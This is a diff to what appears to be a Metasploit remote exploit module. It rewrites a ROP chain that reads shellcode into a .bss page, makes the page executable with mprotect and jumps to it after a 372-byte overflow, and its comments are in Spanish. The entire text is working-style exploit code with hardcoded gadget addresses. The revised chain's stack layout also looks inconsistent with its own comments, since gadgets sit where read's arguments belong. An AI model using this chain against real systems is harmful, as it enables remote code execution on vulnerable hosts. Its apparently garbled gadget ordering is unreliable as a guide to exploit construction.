@@ -20,7 +20,8 @@ class MetasploitModule < Msf::Exploit::Remote
           'Offset'     => 372,
           'Mprotect'   => 0x08073150,   # __mprotect
           'ReadNoCanc' => 0x080726b0,   # __read_nocancel
-          'BssPage'    => 0x0810f000,   # page inside .bss (0x0810ef20..0x081145c8)
+          'RetGadget'  => 0x08073175,   # ret limpio (compensa vDSO)
+          'BssPage'    => 0x0810f000,   # page inside .bss
           'PageLen'    => 0x1000,
         }]
       ],
@@ -43,18 +44,22 @@ class MetasploitModule < Msf::Exploit::Remote
       fail_with(Failure::BadConfig, "Payload too large (#{payload_len} > #{target['PageLen']})")
     end
 
+    # Cadena ret2libc con compensación de vDSO:
+    #   read(0, BssPage, payload_len)  -> ret gadget -> mprotect(BssPage, PageLen, 7)
+    #   -> salto a BssPage
     rop = ''
-    rop << [target['Mprotect']].pack('V')
     rop << [target['ReadNoCanc']].pack('V')
-    rop << [target['BssPage']].pack('V')
-    rop << [target['PageLen']].pack('V')
-    rop << [7].pack('V')
+    rop << [target['RetGadget']].pack('V')   # compensa desplazamiento de vDSO
+    rop << [target['Mprotect']].pack('V')    # retorno falso -> mprotect
+    rop << [0].pack('V')                     # fd
+    rop << [target['BssPage']].pack('V')     # buf
+    rop << [payload_len].pack('V')           # count
 
-    rop << [target['ReadNoCanc']].pack('V')
-    rop << [target['BssPage']].pack('V')
-    rop << [0].pack('V')
-    rop << [target['BssPage']].pack('V')
-    rop << [payload_len].pack('V')
+    rop << [target['Mprotect']].pack('V')
+    rop << [target['BssPage']].pack('V')     # retorno falso -> shellcode
+    rop << [target['BssPage']].pack('V')     # addr
+    rop << [target['PageLen']].pack('V')     # len
+    rop << [7].pack('V')                     # prot
 
     stage1 = 'A' * target['Offset'] + rop + "\n"
     print_status("Sending stage 1 (#{stage1.length} bytes: padding + ROP + newline)")
